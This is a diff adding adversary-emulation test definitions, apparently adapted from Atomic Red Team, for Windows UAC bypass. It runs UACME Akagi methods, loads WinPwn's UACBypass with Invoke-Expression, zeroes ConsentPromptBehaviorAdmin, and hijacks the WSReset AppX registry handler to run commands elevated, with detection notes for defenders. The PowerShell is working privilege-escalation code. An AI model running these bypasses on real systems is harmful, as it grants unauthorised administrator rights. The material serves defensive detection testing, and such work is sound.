+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 7e888ddf-da8b-47cd-9c0b-8387dd582b20
+    name: UAC bypass with UACME (Akagi) method 34
+    description: Runs UACME's Akagi build for method 34, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: 695b2dac-423e-448e-b6ef-5b88e93011d6
+      art_name: UACME Bypass Method 34
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "34 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 34 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 34 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 34 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 9577fcac-ebd5-4f32-9757-d7166b441d66
+    name: UAC bypass with UACME (Akagi) method 39
+    description: Runs UACME's Akagi build for method 39, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: 56163687-081f-47da-bb9c-7b231c5585cf
+      art_name: UACME Bypass Method 39
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "39 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 39 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 39 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 39 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 7226e13b-a000-4c32-a54f-a5a6e51f42f3
+    name: UAC bypass with UACME (Akagi) method 56
+    description: Runs UACME's Akagi build for method 56, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: 235ec031-cd2d-465d-a7ae-68bab281e80e
+      art_name: UACME Bypass Method 56
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "56 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 56 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 56 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 56 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 2d475b7d-25aa-4f34-851d-d97ab52d3ca0
+    name: UAC bypass with UACME (Akagi) method 59
+    description: Runs UACME's Akagi build for method 59, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: dfb1b667-4bb8-4a63-a85e-29936ea75f29
+      art_name: UACME Bypass Method 59
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "59 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 59 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 59 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 59 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 0ece00e6-8224-4522-9114-3517d8b1b73f
+    name: UAC bypass with UACME (Akagi) method 61
+    description: Runs UACME's Akagi build for method 61, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: 7825b576-744c-4555-856d-caf3460dc236
+      art_name: UACME Bypass Method 61
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "61 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 61 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 61 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 61 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 3847a3d8-c65f-46c4-b9d9-af8e1ce4c029
+    name: UAC bypass with WinPwn's magic technique
+    description: Loads WinPwn and runs UACBypass with the magic technique to start cmd.exe elevated. WinPwn may download
+      further scripts from GitHub while it runs.
+    source:
+      type: art
+      art_guid: 964d8bf8-37bc-4fd3-ba36-ad13761ebbcc
+      art_name: WinPwn - UAC Magic
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder;
+        skipped when GitHub is unreachable; only processes started by the test are closed afterwards; success checks
+        the bypass started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-uac-magic
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command UACBypass -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { UACBypass -noninteractive -command "C:\windows\system32\cmd.exe" -technique magic } catch { Write-Error $_; exit 1 }
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "the bypass started no payload: it may be fixed on this build or blocked"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and the bypass starts the payload (a new process appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "#{work_folder}") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn's UACBypass; an auto-elevating binary then starts the payload.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 3ff9fd75-667e-49de-897a-8cb31dd30b68
+    name: UAC bypass with WinPwn's ccmstp technique
+    description: Loads WinPwn and runs UACBypass with the ccmstp technique to start calc.exe elevated. WinPwn may
+      download further scripts from GitHub while it runs.
+    source:
+      type: art
+      art_guid: f3c145f9-3c8d-422c-bd99-296a17a8f567
+      art_name: WinPwn - UAC Bypass ccmstp technique
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder;
+        skipped when GitHub is unreachable; only processes started by the test are closed afterwards; success checks
+        the bypass started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-uac-ccmstp
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command UACBypass -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { UACBypass -noninteractive -command "C:\windows\system32\calc.exe" -technique ccmstp } catch { Write-Error $_; exit 1 }
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "the bypass started no payload: it may be fixed on this build or blocked"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and the bypass starts the payload (a new process appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "#{work_folder}") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn's UACBypass; an auto-elevating binary then starts the payload.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: a778af87-d014-4610-b0ab-5c3bef1462fe
+    name: UAC bypass with WinPwn's DiskCleanup technique
+    description: Loads WinPwn and runs UACBypass with the DiskCleanup technique to start cmd.exe elevated. WinPwn
+      may download further scripts from GitHub while it runs.
+    source:
+      type: art
+      art_guid: 1ed67900-66cd-4b09-b546-2a0ef4431a0c
+      art_name: WinPwn - UAC Bypass DiskCleanup technique
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder;
+        skipped when GitHub is unreachable; only processes started by the test are closed afterwards; success checks
+        the bypass started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-uac-diskcleanup
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command UACBypass -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { UACBypass -noninteractive -command "C:\windows\system32\cmd.exe" -technique DiskCleanup } catch { Write-Error $_; exit 1 }
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "the bypass started no payload: it may be fixed on this build or blocked"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and the bypass starts the payload (a new process appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "#{work_folder}") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn's UACBypass; an auto-elevating binary then starts the payload.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 90d96d9c-e1df-4d5c-bc8c-81e0080362cd
+    name: Admin consent prompt turned off with PowerShell (ConsentPromptBehaviorAdmin = 0)
+    description: Sets ConsentPromptBehaviorAdmin to 0, so administrators are elevated without any prompt.
+    source:
+      type: art
+      art_guid: 251c5936-569f-42f4-9ac2-87a173b9e9b8
+      art_name: Disable UAC admin consent prompt via ConsentPromptBehaviorAdmin registry key
+      changes: The runner records and restores the exact previous value (ART's cleanup reads a variable that only
+        existed in the test's own PowerShell process, so it cannot restore anything); success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+        value: ConsentPromptBehaviorAdmin
+    execute:
+      shell: powershell
+      command: |
+        Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System -Name ConsentPromptBehaviorAdmin -Value 0 -Type Dword -Force
+        if ((Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System).ConsentPromptBehaviorAdmin -ne 0) { Write-Error "the value was not changed"; exit 1 }
+    success_criteria: ConsentPromptBehaviorAdmin is 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Writes of ConsentPromptBehaviorAdmin = 0 outside Group Policy.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 45375079-9247-457b-9efa-ea0136205bff
+    name: UAC bypass through the WSReset AppX handler hijack
+    description: Hijacks the open command of the Store reset app's AppX class (with DelegateExecute) and starts WSReset.exe,
+      which auto-elevates and runs the payload.
+    source:
+      type: art
+      art_guid: 3b96673f-9c92-40f1-8a3e-ca060846f8d9
+      art_name: UAC Bypass with WSReset Registry Modification
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure; the key path is fixed so it can
+        be restored (ART's commandpath input is dropped).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\AppX82a6gwre4fdg3bt635tn5ctqjf8msdd2\Shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\AppX82a6gwre4fdg3bt635tn5ctqjf8msdd2\Shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        $commandpath = "HKCU:\Software\Classes\AppX82a6gwre4fdg3bt635tn5ctqjf8msdd2\Shell\open\command"
+        New-Item $commandpath -Force | Out-Null
+        New-ItemProperty -Path $commandpath -Name "DelegateExecute" -Value "" -Force | Out-Null
+        Set-ItemProperty -Path $commandpath -Name "(default)" -Value "#{payload_command}" -Force -ErrorAction SilentlyContinue | Out-Null
+        Start-Process -FilePath "C:\Windows\System32\WSReset.exe" -WindowStyle Hidden
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
